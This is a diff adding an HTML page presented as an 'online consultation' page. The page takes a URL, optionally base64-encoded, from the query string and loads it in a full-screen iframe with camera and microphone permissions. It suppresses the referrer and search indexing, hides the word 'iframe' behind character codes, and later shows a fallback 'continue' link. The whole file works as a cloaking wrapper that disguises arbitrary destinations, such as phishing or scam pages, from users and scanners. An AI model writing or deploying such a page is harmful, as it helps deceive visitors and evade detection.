@@ -1,0 +1,44 @@
+<!doctype html>
+<html lang="zh-CN"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no,viewport-fit=cover">
+<meta name="robots" content="noindex,nofollow,noarchive">
+<meta name="referrer" content="no-referrer">
+<meta name="format-detection" content="telephone=no">
+<title>在线咨询</title>
+<style>
+html,body{margin:0;padding:0;height:100%;overflow:hidden;background:#fff}
+.f{position:fixed;inset:0;width:100%;height:100%;border:0}
+#b{position:fixed;left:0;right:0;bottom:0;display:none;justify-content:center;padding:12px 14px calc(12px + env(safe-area-inset-bottom));background:#fff;border-top:1px solid #eee;z-index:5}
+#b a{display:inline-block;min-width:140px;text-align:center;padding:11px 20px;border-radius:10px;background:#07c160;color:#fff;text-decoration:none;font:700 15px/1.4 -apple-system,BlinkMacSystemFont,"PingFang SC",sans-serif}
+</style>
+</head><body>
+<div id="b"><a id="l">点击继续访问</a></div>
+<script>
+(function(){
+  function d64(v){
+    v=(v||'').replace(/\s+/g,'').replace(/-/g,'+').replace(/_/g,'/');
+    while(v.length%4) v+='=';
+    try{
+      var r=atob(v),n=new Uint8Array(r.length);
+      for(var i=0;i<r.length;i++) n[i]=r.charCodeAt(i);
+      return new TextDecoder('utf-8').decode(n);
+    }catch(e){ return ''; }
+  }
+  var q=(location.search||'').match(/[?&](?:u|c)=([^#&]+)/);
+  var v=q?q[1]:'';
+  try{ v=decodeURIComponent(v); }catch(e){}
+  var u=/^https?:\/\//i.test(v)?v:d64(v);
+  if(!/^https?:\/\//i.test(u)) return;
+  var tag=String.fromCharCode(105,102,114,97,109,101);
+  var f=document.createElement(tag);
+  f.className='f';
+  f.setAttribute('referrerpolicy','no-referrer');
+  f.setAttribute('allow','fullscreen; autoplay; clipboard-write; camera; microphone');
+  f.src=u;
+  document.body.appendChild(f);
+  var show=function(){ document.getElementById('l').href=u; document.getElementById('b').style.display='flex'; };
+  var t=setTimeout(show,6500);
+  f.addEventListener('load',function(){ clearTimeout(t); });
+})();
+</script>
+</body></html>
